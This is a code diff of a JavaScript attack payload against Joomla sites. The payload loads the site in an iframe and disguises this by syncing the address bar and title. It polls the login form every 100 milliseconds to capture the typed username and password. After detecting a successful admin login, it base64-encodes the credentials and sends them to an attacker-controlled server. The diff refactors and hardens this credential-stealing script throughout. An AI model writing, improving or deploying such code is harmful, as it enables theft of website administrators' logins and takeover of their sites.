@@ -44,7 +44,7 @@ async function executePayload() {
   getUriTitle(joomlaUriPathLogin)
     .then(result => {
       joomlaUriLoginTitle = result;
-      displayLogMsg('Login title: ' + joomlaUriLoginTitle);
+      displayLogMsg('LOGIN PAGE TITLE: ' + joomlaUriLoginTitle);
     })
     .then(result => {
       // SET WINDOW ADDRESS BAR TO LOGIN PAGE URI
@@ -82,44 +82,45 @@ function addIframeToCurrPage() {
       const iframeCurrentUri = ifr.contentWindow.location.href;
       // SET PARENT WINDOW ADDRESS BAR TO CURRENT URI OF IFRAME
       window.history.replaceState(null, null, iframeCurrentUri);
-      displayLogMsg('IFRAME LOADED - URI: ' + iframeCurrentUri);
+      displayLogMsg('PARENT WINDOW - CONTENT UPDATE - URI: ' + iframeCurrentUri);
       // SET PARENT WINDOW TITLE TO CURRENT TITLE OF IFRAME
       getUriTitle(iframeCurrentUri)
         .then(result => {
           window.top.document.title = result;
-          displayLogMsg('IFRAME LOADED - TITLE: ' + result);
+          displayLogMsg('PARENT WINDOW - CONTENT UPDATE - TITLE: ' + result);
         });
       // [CASE] INTERVAL MONITOR EXISTS
       if (intervalMonitor) {
         // STOP INTERVAL FROM REPEATING
         clearInterval(intervalMonitor);
-        displayLogMsg('STOPPED TO MONITOR USER ACTIVITY - UNAUTHENTICATED/AUTHENTICATED');
+        intervalMonitor = null;
+        displayLogMsg('MONITORING USER ACTIVITY - STOP (UNAUTHENTICATED/AUTHENTICATED)');
       }
       // [CASE] USER IS NOT LOGGED IN
       if (!isUserLoggedIn) {
+        // CHECK IF USER CAN ACCESS MANAGE USERS PAGE
+        canUserAccessManageUsersPage().then(result => {
+          // [CASE] USER CAN ACCESS MANAGE USERS PAGE (I.E. USER JUST SUCCESSFULLY LOGGED IN)
+          if (result) {
+            // SET USER STATUS TO LOGGED IN
+            isUserLoggedIn = true;
+            displayLogMsg('USER SUCCESSFULLY LOGGED IN');
+            // EXFILTRATE CREDENTIALS
+            exfilCreds();
+          }
+        });
         // [CASE] CURRENT URI OF IFRAME IS LOGIN PAGE
         if (iframeCurrentUri.split('?')[0] == joomlaUriLogin) {
           displayLogMsg('USER IS NOT LOGGED IN AND CURRENT URI OF IFRAME IS LOGIN PAGE');
           // KEEP MONITORING USER LOGIN INPUT ACTIVITY
-          displayLogMsg('STARTING TO MONITOR USER ACTIVITY - UNAUTHENTICATED');
+          displayLogMsg('MONITOR USER ACTIVITY - START (UNAUTHENTICATED)');
           intervalMonitor = setInterval(() => {
             // GET HTML CONTENT OF IFRAME
-            let ifrHtml = document.getElementById(ifrId).contentDocument;
+            let ifrHtml = ifr.contentDocument;
             // [CASE] HTML OF IFRAME EXISTS (I.E. PAGE SUCCESSFULLY LOADED IN WEB BROWSER WITHIN IFRAME)
             if (ifrHtml) {
               getLoginCreds(ifrHtml);
             }
-            // CHECK IF USER CAN ACCESS MANAGE USERS PAGE
-            canUserAccessManageUsersPage().then(result => {
-              // [CASE] USER IS NOT LOGGED IN AND USER CAN ACCESS MANAGE USERS PAGE (I.E. USER JUST SUCCESSFULLY LOGGED IN)
-              if ((!isUserLoggedIn) && (result)) {
-                // SET USER STATUS TO LOGGED IN
-                isUserLoggedIn = true;
-                displayLogMsg('USER SUCCESSFULLY LOGGED IN');
-                // EXFILTRATE CREDENTIALS
-                exfilCreds();
-              }
-            });
           }, 100);
         }
       }
@@ -127,7 +128,7 @@ function addIframeToCurrPage() {
       else {
         displayLogMsg('USER IS LOGGED IN');
         // KEEP MONITORING USER LOGOUT ACTIVITY
-        displayLogMsg('STARTING TO MONITOR USER ACTIVITY - AUTHENTICATED');
+        displayLogMsg('MONITOR USER ACTIVITY - START (AUTHENTICATED)');
         intervalMonitor = setInterval(() => {
           // CHECK IF USER CAN ACCESS MANAGE USERS PAGE
           canUserAccessManageUsersPage().then(result => {
@@ -155,15 +156,18 @@ async function canUserAccessManageUsersPage() {
     }));
 }
 async function getLoginCreds(inputIfrHtml) {
-  // GET STOLEN USERNAME
-  stolenUsername = inputIfrHtml.getElementById(usernameElementId).value;
-  // GET STOLEN PASSWORD
-  stolenPassword = inputIfrHtml.getElementById(passwordElementId).value;
+  // [CASE] HTML ELEMENTS WITH USERNAME AND PASSWORD FIELDS EXIST IN IFRAME
+  if ((inputIfrHtml.getElementById(usernameElementId)) && (inputIfrHtml.getElementById(passwordElementId))) {
+    // GET STOLEN USERNAME
+    stolenUsername = inputIfrHtml.getElementById(usernameElementId).value;
+    // GET STOLEN PASSWORD
+    stolenPassword = inputIfrHtml.getElementById(passwordElementId).value;
+  }
   return;
 }
 async function exfilCreds() {
+  displayLogMsg('EXFILTRATING CREDENTIALS: ' + stolenUsername + ':' + stolenPassword);
   await getUri(attVpsExfilCreds + '?user=' + encodeURIComponent(btoa(stolenUsername)) + '&pass=' + encodeURIComponent(btoa(stolenPassword)));
-  displayLogMsg('EXFILTRATING CREDS: ' + stolenUsername + ':' + stolenPassword);
 }
 async function getUri(inputUri) {
   return await fetch(inputUri, { cache: 'no-store' }, { mode: 'no-cors' });
